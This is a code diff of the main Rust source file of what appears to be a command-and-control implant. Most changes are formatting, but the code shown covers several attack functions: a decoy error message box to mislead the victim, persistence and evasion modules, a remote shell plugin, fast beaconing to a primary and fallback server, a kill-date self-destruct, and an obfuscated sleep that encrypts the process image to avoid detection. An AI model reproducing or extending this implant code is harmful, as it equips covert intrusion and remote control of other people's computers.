@@ -14,17 +14,17 @@ use std::sync::Arc;
 use std::time::Duration;
 use tokio::sync::{RwLock, mpsc};
 
+mod bench;
+mod conditions;
 mod config;
+pub mod debug_log;
+mod dispatcher;
+mod evasion;
 mod persistence;
 pub mod plugins;
-mod sys;
-mod bench;
-mod transport;
-mod dispatcher;
 pub mod sleep_obf;
-mod evasion;
-mod conditions;
-pub mod debug_log;
+mod sys;
+mod transport;
 
 #[cfg(windows)]
 struct SchedulerPeriodGuard;
@@ -48,10 +48,16 @@ impl Drop for SchedulerPeriodGuard {
     }
 }
 
+use tracing_subscriber::{fmt, layer::SubscriberExt, util::SubscriberInitExt};
+
 #[tokio::main]
 async fn main() {
+    tracing_subscriber::registry()
+        .with(fmt::layer().with_target(false).with_thread_ids(true))
+        .init();
+
     let _ = rustls::crypto::ring::default_provider().install_default();
-    
+
     if let Err(e) = run_main().await {
         tracing::error!("Client error: {:?}", e);
         std::process::exit(1);
@@ -60,10 +66,10 @@ async fn main() {
 
 #[cfg(windows)]
 fn spawn_decoy_messagebox(title: &str, message: &str, icon_type: &str) {
-    use windows::core::PCWSTR;
     use windows::Win32::UI::WindowsAndMessaging::{
-        MessageBoxW, MESSAGEBOX_STYLE, MB_OK, MB_ICONERROR, MB_ICONWARNING, MB_ICONINFORMATION
+        MB_ICONERROR, MB_ICONINFORMATION, MB_ICONWARNING, MB_OK, MESSAGEBOX_STYLE, MessageBoxW,
     };
+    use windows::core::PCWSTR;
 
     let title_wide: Vec<u16> = title.encode_utf16().chain(Some(0)).collect();
     let message_wide: Vec<u16> = message.encode_utf16().chain(Some(0)).collect();
@@ -92,18 +98,17 @@ async fn run_main() -> Result<()> {
 
     #[cfg(windows)]
     unsafe {
-        use windows::Win32::UI::HiDpi::{SetProcessDpiAwarenessContext, DPI_AWARENESS_CONTEXT_PER_MONITOR_AWARE_V2};
+        use windows::Win32::UI::HiDpi::{
+            DPI_AWARENESS_CONTEXT_PER_MONITOR_AWARE_V2, SetProcessDpiAwarenessContext,
+        };
         let _ = SetProcessDpiAwarenessContext(DPI_AWARENESS_CONTEXT_PER_MONITOR_AWARE_V2);
     }
 
     #[cfg(windows)]
     persistence::kill_other_instances();
 
-
-    tracing_subscriber::fmt::init();
-
     let args: Vec<String> = std::env::args().collect();
-    
+
     // Handle standalone and headless benchmarks (CLI mode)
     if bench::handle_benchmark_args(&args).await? {
         return Ok(());
@@ -121,7 +126,9 @@ async fn run_main() -> Result<()> {
     let cfg = config::Config::load()?;
 
     #[cfg(windows)]
-    if let Some(msg) = &cfg.msgbox_message && !msg.trim().is_empty() {
+    if let Some(msg) = &cfg.msgbox_message
+        && !msg.trim().is_empty()
+    {
         let title = cfg.msgbox_title.as_deref().unwrap_or("Error");
         let icon = cfg.msgbox_icon.as_deref().unwrap_or("error");
         spawn_decoy_messagebox(title, msg, icon);
@@ -148,7 +155,11 @@ async fn run_main() -> Result<()> {
                 .unwrap_or_default()
                 .as_secs();
             if now > kill_date {
-                tracing::warn!("Self-destruct: Current time ({}) is past the configured kill-date ({})", now, kill_date);
+                tracing::warn!(
+                    "Self-destruct: Current time ({}) is past the configured kill-date ({})",
+                    now,
+                    kill_date
+                );
                 std::process::exit(0);
             }
         }
@@ -166,7 +177,7 @@ async fn run_main() -> Result<()> {
     // Register active skills / capability plugins
     let mut plugin_manager = plugins::PluginManager::new(response_sender.clone());
     plugin_manager.register(Box::new(plugins::SystemInfoPlugin::new()));
-    
+
     let streaming_flag = plugin_manager.streaming_flag();
     plugin_manager.register(Box::new(plugins::ShellPlugin::new(
         response_sender.clone(),
@@ -223,7 +234,10 @@ async fn run_main() -> Result<()> {
         if fast_mode_ticks > 0 {
             sleep_time = 0.2;
             fast_mode_ticks -= 1;
-            tracing::debug!("Fast beaconing active ({} ticks remaining)", fast_mode_ticks);
+            tracing::debug!(
+                "Fast beaconing active ({} ticks remaining)",
+                fast_mode_ticks
+            );
         }
         let mut success = false;
 
@@ -245,15 +259,20 @@ async fn run_main() -> Result<()> {
                             tracing::error!("Failed to establish connection: {}", e);
                             None
                         }
-                    }
+                    },
                 };
-            },
+            }
             Err(e) => tracing::error!("Failed to initiate connection: {}", e),
         }
 
         // Try Fallback connection if primary failed and fallback is configured
-        if connection_opt.is_none() && let Some(fallback_addr) = cfg.fallback_addr {
-            tracing::info!("Primary connection failed. Attempting connection to fallback address: {}", fallback_addr);
+        if connection_opt.is_none()
+            && let Some(fallback_addr) = cfg.fallback_addr
+        {
+            tracing::info!(
+                "Primary connection failed. Attempting connection to fallback address: {}",
+                fallback_addr
+            );
             match endpoint.connect(fallback_addr, &cfg.server_name) {
                 Ok(connecting) => {
                     connection_opt = match connecting.into_0rtt() {
@@ -270,9 +289,9 @@ async fn run_main() -> Result<()> {
                                 tracing::error!("Failed to establish fallback connection: {}", e);
                                 None
                             }
-                        }
+                        },
                     };
-                },
+                }
                 Err(e) => tracing::error!("Failed to initiate fallback connection: {}", e),
             }
         }
@@ -303,11 +322,13 @@ async fn run_main() -> Result<()> {
                     tracing::error!("Connection error: {}", e);
                     let mut re_enroll = false;
                     for cause in e.chain() {
-                        if let Some(quinn::ConnectionError::ApplicationClosed(ac)) = cause.downcast_ref::<quinn::ConnectionError>()
-                            && ac.reason.as_ref() == b"re-enroll" {
-                                re_enroll = true;
-                                break;
-                            }
+                        if let Some(quinn::ConnectionError::ApplicationClosed(ac)) =
+                            cause.downcast_ref::<quinn::ConnectionError>()
+                            && ac.reason.as_ref() == b"re-enroll"
+                        {
+                            re_enroll = true;
+                            break;
+                        }
                     }
                     if re_enroll {
                         tracing::info!("Server requested re-enrollment. Resetting beacon state.");
@@ -315,7 +336,7 @@ async fn run_main() -> Result<()> {
                     }
                 }
             }
-            
+
             // Gracefully close connection after check-in/streaming is finished
             connection.close(0u32.into(), b"beacon_complete");
             let _ = endpoint.wait_idle().await;
@@ -350,19 +371,25 @@ async fn run_main() -> Result<()> {
 
         tracing::debug!("Sleeping for {:.2} seconds...", final_sleep);
         let sleep_duration = Duration::from_secs_f64(final_sleep);
-        
-        // Use the new obfuscated sleep routine in a blocking task so we don't block the Tokio executor 
+
+        // Use the new obfuscated sleep routine in a blocking task so we don't block the Tokio executor
         // while the main thread sleeps and the image is encrypted.
         // We recover from panics instead of crashing the entire client.
         match tokio::task::spawn_blocking(move || {
             // Recover from poisoned mutex (e.g. if window watcher panicked while holding it)
-            let _guard = crate::sys::SLEEP_PAUSE.lock()
+            let _guard = crate::sys::SLEEP_PAUSE
+                .lock()
                 .unwrap_or_else(|e| e.into_inner());
             crate::sleep_obf::obfuscated_sleep(sleep_duration);
-        }).await {
-            Ok(()) => {},
+        })
+        .await
+        {
+            Ok(()) => {}
             Err(e) => {
-                tracing::error!("Obfuscated sleep panicked: {}. Falling back to plain sleep.", e);
+                tracing::error!(
+                    "Obfuscated sleep panicked: {}. Falling back to plain sleep.",
+                    e
+                );
                 tokio::time::sleep(Duration::from_secs_f64(final_sleep)).await;
             }
         }
